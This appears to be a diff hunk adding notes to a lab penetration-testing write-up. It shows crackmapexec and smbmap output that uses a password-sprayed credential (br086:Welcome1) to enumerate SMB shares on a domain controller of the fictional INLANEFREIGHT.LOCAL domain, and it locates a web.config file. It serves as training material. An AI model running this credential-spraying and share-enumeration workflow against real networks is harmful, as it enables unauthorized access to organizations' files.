@@ -419,3 +419,82 @@ Version: dev (9cfb81e) - 11/30/26 - Ronnie Flathers @ropnop
 2026/11/30 08:31:26 >  [+] VALID LOGIN:  BR086@INLANEFREIGHT.LOCAL:Welcome1
 2026/11/30 08:31:26 >  Done! Tested 2902 logins (1 successes) in 13.672 seconds
 ```
+
+```
+crackmapexec smb 172.16.7.3 -u br086 -p Welcome1 --shares                                                                                                                                                                             
+SMB         172.16.7.3      445    DC01             [*] Windows 10.0 Build 17763 x64 (name:DC01) (domain:INLANEFREIGHT.LOCAL) (signing:True) (SMBv1:False)
+SMB         172.16.7.3      445    DC01             [+] INLANEFREIGHT.LOCAL\br086:Welcome1 
+SMB         172.16.7.3      445    DC01             [+] Enumerated shares
+SMB         172.16.7.3      445    DC01             Share           Permissions     Remark
+SMB         172.16.7.3      445    DC01             -----           -----------     ------
+SMB         172.16.7.3      445    DC01             ADMIN$                          Remote Admin
+SMB         172.16.7.3      445    DC01             C$                              Default share
+SMB         172.16.7.3      445    DC01             Department Shares READ            Share for department users
+SMB         172.16.7.3      445    DC01             IPC$            READ            Remote IPC
+SMB         172.16.7.3      445    DC01             NETLOGON        READ            Logon server share 
+SMB         172.16.7.3      445    DC01             SYSVOL          READ            Logon server share 
+
+```
+
+```
+smbmap -u br086 -p Welcome1 -H 172.16.7.3 -R "Department Shares"                                                                                                                                                                      
+[+] IP: 172.16.7.3:445  Name: inlanefreight.local                               
+        Disk                                                    Permissions     Comment
+        ----                                                    -----------     -------
+        Department Shares                                       READ ONLY
+        .\Department Shares\*
+        dr--r--r--                0 Fri Apr  1 11:04:17 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:17 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:51 2022    Accounting
+        dr--r--r--                0 Fri Apr  1 11:04:46 2022    Executives
+        dr--r--r--                0 Fri Apr  1 11:04:41 2022    Finance
+        dr--r--r--                0 Fri Apr  1 11:04:25 2022    HR
+        dr--r--r--                0 Fri Apr  1 11:04:19 2022    IT
+        dr--r--r--                0 Fri Apr  1 11:04:35 2022    Marketing
+        dr--r--r--                0 Fri Apr  1 11:04:30 2022    R&D
+        .\Department Shares\Accounting\*
+        dr--r--r--                0 Fri Apr  1 11:04:51 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:51 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:05:17 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:54 2022    Public
+        .\Department Shares\Executives\*
+        dr--r--r--                0 Fri Apr  1 11:04:46 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:46 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:05:15 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:49 2022    Public
+        .\Department Shares\Finance\*
+        dr--r--r--                0 Fri Apr  1 11:04:41 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:41 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:05:12 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:43 2022    Public
+        .\Department Shares\HR\*
+        dr--r--r--                0 Fri Apr  1 11:04:25 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:25 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:05:04 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:27 2022    Public
+        .\Department Shares\IT\*
+        dr--r--r--                0 Fri Apr  1 11:04:19 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:19 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:56 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:22 2022    Public
+        .\Department Shares\IT\Private\*
+        dr--r--r--                0 Fri Apr  1 11:04:56 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:56 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:04:59 2022    Development
+        .\Department Shares\IT\Private\Development\*
+        dr--r--r--                0 Fri Apr  1 11:04:59 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:59 2022    ..
+        fr--r--r--             1203 Fri Apr  1 11:05:02 2022    web.config
+        .\Department Shares\Marketing\*
+        dr--r--r--                0 Fri Apr  1 11:04:35 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:35 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:05:10 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:38 2022    Public
+        .\Department Shares\R&D\*
+        dr--r--r--                0 Fri Apr  1 11:04:30 2022    .
+        dr--r--r--                0 Fri Apr  1 11:04:30 2022    ..
+        dr--r--r--                0 Fri Apr  1 11:05:07 2022    Private
+        dr--r--r--                0 Fri Apr  1 11:04:33 2022    Public
+┌─[htb-student@skills-par01]─[~]
+└──╼ $                           
+```
